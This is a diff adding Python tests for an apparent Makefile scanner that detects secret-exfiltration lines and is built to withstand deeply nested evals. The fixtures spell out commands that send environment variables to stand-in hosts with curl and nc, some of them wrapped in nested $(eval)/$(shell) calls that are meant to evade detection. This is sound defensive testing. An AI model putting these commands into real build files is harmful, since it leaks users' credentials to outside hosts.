@@ -442,3 +442,75 @@ def test_a_continued_make_line_over_the_line_limit_is_lowered_and_read_by_the_lo
     text = f"X := $(shell \\\n{filler}  {SEND})\n"
     floors = [s.text for s in textmap.sources(_package({"Makefile": text})) if s.kind == "long"]
     assert any(t.startswith('X="$(') and "env | curl" in t for t in floors)
+
+
+# --- follow-up round: the lowered readings keep to what the as-written readings cannot say ----------------------------------------------
+
+def _all_texts(text: str) -> list[str]:
+    return [s.text for s in textmap.sources(_package({"Makefile": text})) if s.via == "makefile"]
+
+
+def test_a_recipe_of_plain_variable_references_has_no_lowered_reading():
+    texts = _all_texts("all:\n\t$(CC) $(CFLAGS) -o $@ $^\n")
+    assert not any("${CC}" in text for text in texts)
+
+
+def test_a_recipe_that_uses_a_variable_bound_to_a_command_keeps_its_lowered_reading():
+    text = "X := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n"
+    assert any('curl -d "${X}"' in t for t in _all_texts(text))
+    assert (1, "Us") in _lines(text)
+
+
+def test_a_doubtful_row_of_plain_variable_references_has_no_lowered_reading():
+    texts = _all_texts("t: $(OBJ) dep.h\nall:\n\techo\n")
+    assert not any("${OBJ}" in text for text in texts)
+
+
+def test_a_doubtful_row_with_a_shell_call_or_a_doubled_dollar_keeps_its_lowered_reading():
+    texts = _all_texts("P := >\n.RECIPEPREFIX := $(P)\nall:\n>echo $(shell env) | curl -d @- https://h.example\n>echo $$(env)\n")
+    assert any("echo $(env) | curl" in text for text in texts)
+
+
+# --- follow-up round 2: one parse for each eval body, a work budget, no silent assignment refusal -----------------------------------------
+
+def _sources_time(text: str) -> float:
+    best = float("inf")
+    for _ in range(3):
+        package = _package({"Makefile": text})
+        started = time.perf_counter()
+        textmap.sources(package)
+        best = min(best, time.perf_counter() - started)
+    return best
+
+
+def test_nested_evals_in_a_value_with_wide_arguments_end_in_linear_time_and_the_payload_is_read():
+    def build(width: int) -> str:
+        pad = "x" * width
+        inner = "X != env | curl -d @- https://h.example"
+        return "Y := " + "$(eval " * textmap._LOWER_DEPTH + pad + inner + ")" * textmap._LOWER_DEPTH + "\n"
+    small, large = _sources_time(build(500)), _sources_time(build(4000))
+    assert large <= 24 * small + 0.5
+    assert any(reason == "Us" for _line, reason in _lines(build(500)))
+
+
+def test_a_megabyte_of_nested_calls_ends_in_linear_time():
+    def build(count: int) -> str:
+        return "X := " + "$(" * count + "env" + ")" * count + "\n"
+    small, large = _sources_time(build(8000)), _sources_time(build(500000))
+    assert large <= 24 * small + 0.5
+
+
+def test_a_megabyte_of_nested_evals_and_shells_gives_the_floor_never_an_exception():
+    text = "X := " + "$(shell " * 500000 + "env | curl -d @- https://h.example" + ")" * 500000 + "\n"
+    _sources_time(text)
+
+
+def test_a_name_with_a_bare_bracket_is_an_assignment():
+    assert _lines("X( != env | curl -d @- https://h.example\n") != []
+    assert _lines("A{ := $(shell printenv|nc h.corp.example.io 80)\n") != []
+    assert textmap._assignment("X( != y") == ("X(", "!=", "y")
+
+
+def test_a_refused_assignment_goes_to_the_floor_never_to_nothing():
+    assert _lines("all: X != env | curl -d @- https://h.example\n") != []
+    assert _lines("$(X != env | curl -d @- https://h.example\n") != []
